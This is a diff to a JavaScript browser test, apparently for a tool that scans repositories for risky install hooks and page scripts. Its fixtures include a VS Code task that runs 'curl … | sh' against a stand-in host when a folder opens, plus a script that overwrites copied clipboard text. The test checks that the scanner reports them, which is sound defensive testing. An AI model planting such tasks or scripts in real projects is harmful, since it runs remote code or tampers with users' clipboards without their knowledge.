@@ -68,9 +68,14 @@ test("browser verifies the locked archive and reports late install entries", asy
             ? `# yarn lockfile v1\n\nhook-fixture@^1.0.0:\n  version "1.0.0"\n  integrity sha512-${hash}\n`
             : '__metadata: {version: 8}\n"hook-fixture@npm:^1.0.0":\n  version: 1.0.0\n  resolution: "hook-fixture@npm:1.0.0"\n  checksum: 10/example\n';
         }
-        if (format === "npm") files[".vscode/tasks.json"] = JSON.stringify({tasks:[{
-          type:"shell", runOptions:{runOn:"folderOpen"}, command:"curl https://fixture.invalid/sample | sh",
-        }]});
+        if (format === "npm") {
+          files[".vscode/tasks.json"] = JSON.stringify({tasks:[{
+            type:"shell", runOptions:{runOn:"folderOpen"}, command:"curl https://fixture.invalid/sample | sh",
+          }]});
+          files["page.html"] = '<script src="./page_files/saved.js.download"></script>';
+          files["page_files/saved.js.download"] = 'document.addEventListener("copy", event => {\n' +
+            '  event.clipboardData.setData("text/plain", "Example");\n  event.preventDefault();\n});';
+        }
         let downloads = 0;
         const unexpected = [];
         await page.setRequestInterception(true);
@@ -89,6 +94,10 @@ test("browser verifies the locked archive and reports late install entries", asy
             return req.respond({ headers, body: JSON.stringify([{ sha }]) });
           if (url.origin === "https://api.github.com" && url.pathname === "/repos/fixture/repo/commits/" + sha)
             return req.respond({headers, body: JSON.stringify({sha})});
+          if (url.origin === "https://api.github.com" && url.pathname === "/repos/fixture/repo/git/trees/" + sha)
+            return req.respond({ headers, body: JSON.stringify({ truncated: false,
+              tree: Object.entries(files).map(([path, text]) => ({ path, type: "blob", mode: "100644", size: Buffer.byteLength(text) })),
+            }) });
           const prefix = `https://raw.githubusercontent.com/fixture/repo/${sha}/`;
           if (req.url().startsWith(prefix)) {
             const body = files[req.url().slice(prefix.length)];
@@ -116,6 +125,13 @@ test("browser verifies the locked archive and reports late install entries", asy
         await page.waitForSelector(".report-coverage");
         assert.deepEqual(unexpected, []);
         assert.equal(downloads, 1);
+        if (format === "npm") {
+          const clipboard = await page.$eval(
+            `.findings a[href="https://github.com/fixture/repo/blob/${sha}/page_files/saved.js.download#L2"]`,
+            link => link.closest("li").textContent,
+          );
+          assert.match(clipboard, /Clipboard text overwrite on copy/);
+        }
         const coverage = await page.$eval(".file-coverage", el => el.textContent);
         const links = await page.$$eval('.findings a[href="https://www.npmjs.com/package/hook-fixture/v/1.0.0"]',
           nodes => nodes.map(n => n.parentElement.textContent));
